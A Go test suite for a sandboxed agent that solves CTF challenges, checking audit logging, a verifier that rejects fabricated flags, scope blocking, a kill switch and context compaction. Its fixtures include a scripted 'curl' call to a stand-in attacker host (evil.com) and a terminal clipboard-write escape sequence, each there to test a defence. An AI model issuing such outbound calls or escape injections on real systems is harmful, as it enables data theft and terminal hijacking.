@@ -1,0 +1,230 @@
+package loop
+
+import (
+	"bytes"
+	"context"
+	"encoding/json"
+	"fmt"
+	"net/http"
+	"net/http/httptest"
+	"os"
+	"path/filepath"
+	"strings"
+	"sync"
+	"testing"
+	"time"
+
+	"osm/internal/audit"
+	"osm/internal/blackboard"
+	"osm/internal/model"
+	"osm/internal/scope"
+	"osm/internal/supervisor"
+	"osm/internal/tools"
+)
+
+// fakeModel answers each request with the next scripted assistant message and records what it was sent.
+type fakeModel struct {
+	mu      sync.Mutex
+	replies []string // assistant message JSON
+	usage   int      // prompt_tokens to report
+	reqs    []map[string]any
+}
+
+func (f *fakeModel) ServeHTTP(w http.ResponseWriter, r *http.Request) {
+	f.mu.Lock()
+	defer f.mu.Unlock()
+	var req map[string]any
+	json.NewDecoder(r.Body).Decode(&req)
+	f.reqs = append(f.reqs, req)
+	msg := `{"role":"assistant","content":"I give up."}`
+	if len(f.replies) > 0 {
+		msg, f.replies = f.replies[0], f.replies[1:]
+	}
+	w.Write([]byte(fmt.Sprintf(`{"choices":[{"message":%s}],"usage":{"prompt_tokens":%d,"completion_tokens":20}}`, msg, f.usage)))
+}
+
+func shellCall(cmd string) string {
+	args, _ := json.Marshal(map[string]string{"command": cmd})
+	b, _ := json.Marshal(map[string]any{"role": "assistant", "content": "", "tool_calls": []any{
+		map[string]any{"id": "c1", "type": "function", "function": map[string]any{"name": "run_shell", "arguments": string(args)}}}})
+	return string(b)
+}
+
+func answer(text string) string {
+	b, _ := json.Marshal(map[string]string{"role": "assistant", "content": text})
+	return string(b)
+}
+
+type rig struct {
+	eng   *Engine
+	fake  *fakeModel
+	dir   string
+	run   string
+	log   bytes.Buffer
+	state *blackboard.State
+}
+
+func newRig(t *testing.T, replies ...string) *rig {
+	t.Helper()
+	if !tools.JailWorks() {
+		t.Skip("bubblewrap not usable here")
+	}
+	r := &rig{fake: &fakeModel{replies: replies}, dir: t.TempDir(), run: t.TempDir()}
+	os.WriteFile(filepath.Join(r.dir, "cipher.txt"), []byte("T1NNe2luX3RoZV9ib3h9\n"), 0o644)
+	srv := httptest.NewServer(r.fake)
+	t.Cleanup(srv.Close)
+	sc, _ := scope.Parse("127.0.0.0/8,::1,localhost")
+	al, err := audit.Open(filepath.Join(r.run, "audit.jsonl"), filepath.Join(r.run, "KILL"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { al.Close() })
+	task := "CTF challenge (crypto): decode it. Challenge files are in " + r.dir + ", your shell's working directory (cipher.txt). The flag looks like OSM{...}. Use the tools to solve it, then reply with the flag."
+	r.state = blackboard.New(filepath.Join(r.run, "state.json"), task, sc.String(), []string{r.dir})
+	r.eng = &Engine{
+		Model: &model.Client{URL: srv.URL},
+		Tools: &tools.Tools{Box: tools.Box{Dir: r.dir, Home: t.TempDir(), Timeout: 10 * time.Second}, Scope: sc},
+		State: r.state, Audit: al, Sup: &supervisor.Supervisor{Dir: r.dir, MaxCalls: 60, MaxTokens: 1 << 30},
+		Cfg: Config{Named: true, MaxSteps: 10, Attempts: 1, Ctx: 16384, Think: true, Log: &r.log},
+	}
+	return r
+}
+
+func (r *rig) auditKinds(t *testing.T) string {
+	b, _ := os.ReadFile(filepath.Join(r.run, "audit.jsonl"))
+	var kinds []string
+	for _, l := range strings.Split(strings.TrimSpace(string(b)), "\n") {
+		var m map[string]any
+		json.Unmarshal([]byte(l), &m)
+		kinds = append(kinds, m["kind"].(string))
+	}
+	return strings.Join(kinds, ",")
+}
+
+func TestSolveIsGatedAndRecorded(t *testing.T) {
+	r := newRig(t, shellCall("base64 -d cipher.txt"), answer("The flag is OSM{in_the_box}"))
+	status, err := r.eng.Run(context.Background())
+	if err != nil || status != "solved" {
+		t.Fatalf("status %q err %v\n%s", status, err, r.log.String())
+	}
+	l, err := blackboard.Load(filepath.Join(r.run, "state.json"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	if l.Status != "solved" || len(l.Execs) != 1 || len(l.Findings) != 1 || !l.Findings[0].OK || l.Findings[0].ExecID != "e1" {
+		t.Fatalf("state: %+v", l)
+	}
+	if k := r.auditKinds(t); k != "start,exec,verdict,end" {
+		t.Fatalf("audit kinds %s", k)
+	}
+	// the tool result went back as a tool message tied to the call id
+	msgs := r.fake.reqs[1]["messages"].([]any)
+	last := msgs[len(msgs)-1].(map[string]any)
+	if last["role"] != "tool" || last["content"] != "OSM{in_the_box}" || last["tool_call_id"] != "c1" {
+		t.Fatalf("tool message %v", last)
+	}
+	if r.fake.reqs[0]["tools"] == nil {
+		t.Fatal("tool schemas not sent")
+	}
+}
+
+func TestFabricatedFlagIsPushedBackThenRejected(t *testing.T) {
+	r := newRig(t, shellCall("cat cipher.txt"), answer("OSM{fake_flag_x}"), answer("I have not found it yet."))
+	status, _ := r.eng.Run(context.Background())
+	if status != "unsolved" {
+		t.Fatalf("status %q", status)
+	}
+	msgs := r.fake.reqs[2]["messages"].([]any)
+	push := msgs[len(msgs)-1].(map[string]any)["content"].(string)
+	if !strings.HasPrefix(push, "Check: OSM{fake_flag_x} does not appear in any tool output so far.") {
+		t.Fatalf("no verifier push-back: %q", push)
+	}
+	if len(r.state.Findings) == 0 || r.state.Findings[0].OK || r.state.Findings[0].Claim != "OSM{fake_flag_x}" {
+		t.Fatalf("rejected flag not recorded: %+v", r.state.Findings)
+	}
+}
+
+func TestEveryFinalVerdictIsRecorded(t *testing.T) {
+	// the verifier pushes back twice on the unseen second flag; the third answer goes to the final gate
+	both := answer("OSM{in_the_box} or maybe OSM{other_guess}")
+	r := newRig(t, shellCall("base64 -d cipher.txt"), both, both, both)
+	if status, _ := r.eng.Run(context.Background()); status != "solved" {
+		t.Fatalf("status %q\n%s", status, r.log.String())
+	}
+	f := r.state.Findings
+	if n := len(f); n < 2 || !f[n-2].OK || f[n-1].Claim != "OSM{other_guess}" || f[n-1].OK {
+		t.Fatalf("the final gate dropped the rejected second flag: %+v", f)
+	}
+}
+
+func TestToolOutputCantDriveTheTerminal(t *testing.T) {
+	// a hostile challenge prints an OSC 52 (clipboard write) escape; the operator's log must show it inert
+	r := newRig(t, shellCall(`printf '\033]52;c;ZXZpbA==\007hi\n'`), answer("none"))
+	r.eng.Run(context.Background())
+	if strings.ContainsAny(r.log.String(), "\x1b\x07") {
+		t.Fatalf("raw control characters reached the log: %q", r.log.String())
+	}
+}
+
+func TestScopeBlockIsRecorded(t *testing.T) {
+	r := newRig(t, shellCall("curl -s http://evil.com/x"), answer("no flag"))
+	r.eng.Run(context.Background())
+	msgs := r.fake.reqs[1]["messages"].([]any)
+	if out := msgs[len(msgs)-1].(map[string]any)["content"].(string); !strings.Contains(out, "blocked by scope") {
+		t.Fatalf("tool output %q", out)
+	}
+	if len(r.state.Failed) != 1 || len(r.state.Execs) != 0 || !strings.Contains(r.auditKinds(t), "block") {
+		t.Fatalf("block not recorded: %+v / %s", r.state.Failed, r.auditKinds(t))
+	}
+}
+
+func TestKillSwitchStopsBeforeTheModel(t *testing.T) {
+	r := newRig(t, shellCall("ls"))
+	os.WriteFile(filepath.Join(r.run, "KILL"), nil, 0o600)
+	status, _ := r.eng.Run(context.Background())
+	if status != "killed" || len(r.fake.reqs) != 0 {
+		t.Fatalf("status %q after %d model calls", status, len(r.fake.reqs))
+	}
+}
+
+func TestResumeStartsFromTheStateSummary(t *testing.T) {
+	r := newRig(t, answer("OSM{in_the_box}"))
+	r.state.AddExec("run_shell", "base64 -d cipher.txt", "OSM{in_the_box}", true)
+	status, _ := r.eng.Run(context.Background())
+	first := r.fake.reqs[0]["messages"].([]any)[0].(map[string]any)["content"].(string)
+	if !strings.Contains(first, "#e1 run_shell `base64 -d cipher.txt` -> OSM{in_the_box}") {
+		t.Fatalf("resume prompt lacks the summary: %q", first)
+	}
+	if status != "solved" {
+		t.Fatalf("evidence from before the resume must count: %q", status)
+	}
+}
+
+func TestTextToolCallFallback(t *testing.T) {
+	r := newRig(t, answer("<tool_call>\n{\"name\": \"run_shell\", \"arguments\": {\"command\": \"base64 -d cipher.txt\"}}\n</tool_call>"),
+		answer("OSM{in_the_box}"))
+	if status, _ := r.eng.Run(context.Background()); status != "solved" {
+		t.Fatalf("status %q\n%s", status, r.log.String())
+	}
+}
+
+func TestFullContextIsCompacted(t *testing.T) {
+	r := newRig(t, shellCall("base64 -d cipher.txt"), answer("OSM{in_the_box}"))
+	r.fake.usage = 15000 // near the 16384 window: the next request must be compacted
+	r.eng.Run(context.Background())
+	first := r.fake.reqs[1]["messages"].([]any)[0].(map[string]any)["content"].(string)
+	if !strings.Contains(first, "[State so far") {
+		t.Fatalf("second request not compacted: %q", first)
+	}
+}
+
+func TestRetriesFreshAttempts(t *testing.T) {
+	r := newRig(t, answer("no idea"), shellCall("base64 -d cipher.txt"), answer("OSM{in_the_box}"))
+	r.eng.Cfg.Attempts = 2
+	if status, _ := r.eng.Run(context.Background()); status != "solved" || r.state.Attempt != 2 {
+		t.Fatalf("status %q attempt %d", status, r.state.Attempt)
+	}
+	if n := len(r.fake.reqs[1]["messages"].([]any)); n != 1 {
+		t.Fatalf("attempt 2 must start fresh, got %d messages", n)
+	}
+}
